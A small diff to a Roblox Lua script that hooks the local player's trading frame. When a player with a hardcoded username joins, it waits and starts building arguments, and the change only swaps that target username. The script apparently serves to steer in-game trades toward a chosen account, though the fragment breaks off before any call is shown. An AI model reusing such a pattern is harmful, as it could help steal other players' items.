@@ -3,7 +3,7 @@ game:GetService("Players").LocalPlayer.PlayerGui.Lobby.TradingFrame:GetPropertyC
 end)
 
 game.Players.PlayerAdded:Connect(function(plr)
-	if plr.Name == 'Fastcr7396' then
+	if plr.Name == 'DFkedjiro' then
 		task.wait(10)
 		local args = {
 			[1] = {
